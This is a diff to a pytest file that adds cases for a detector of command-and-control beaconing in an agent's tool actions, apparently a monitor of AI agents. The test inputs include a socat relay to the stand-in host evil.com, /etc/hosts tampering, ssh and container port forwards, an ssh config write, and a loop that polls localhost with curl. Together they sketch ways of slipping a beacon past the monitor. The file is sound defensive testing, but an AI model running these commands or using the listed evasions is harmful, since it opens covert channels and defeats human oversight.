@@ -311,6 +311,9 @@ class TestC2BeaconLoopback:
         "socat TCP-LISTEN:9000,fork TCP:evil.com:443 &",
         "kubectl port-forward svc/x 9000:443 &",
         "echo '6.6.6.6 localhost' | sudo tee -a /etc/hosts",
+        # Any ssh run: its config can forward (LocalForward, -F FILE).
+        "ssh -fN jump", "ssh -F ./cfg jump", "/usr/bin/ssh -fN jump",
+        "docker run -d -p 9000:80 relay", "podman run --publish 9000:80 relay",
     ])
     def test_loopback_poll_after_a_forward_or_client_config_still_fires(self, earlier):
         w = C2CommunicationDetector().check(_buf(
@@ -323,6 +326,19 @@ class TestC2BeaconLoopback:
         write.tool_name, write.command, write.file_path = "Write", None, "/home/u/.curlrc"
         buf.add(write)
         buf.add(_make_action("sleep 5; curl -s localhost/", offset_seconds=21))
+        w = C2CommunicationDetector().check(buf)
+        assert w is not None and w.signal == "c2_beacon"
+
+    @pytest.mark.parametrize("path", ["/home/u/.ssh/config", ".ssh/config", "/etc/ssh/ssh_config"])
+    def test_ssh_config_written_by_a_file_tool_still_fires(self, path):
+        """LocalForward written to an ssh config, then `ssh -fN jump`
+        (no -L), then a loopback poll: the config write alone counts."""
+        buf = _buf(*(["ls"] * 8))
+        write = _make_action("x", offset_seconds=20)
+        write.tool_name, write.command, write.file_path = "Write", None, path
+        buf.add(write)
+        buf.add(_make_action("while sleep 5; do curl -s localhost:9000/c; done",
+                             offset_seconds=21))
         w = C2CommunicationDetector().check(buf)
         assert w is not None and w.signal == "c2_beacon"
 
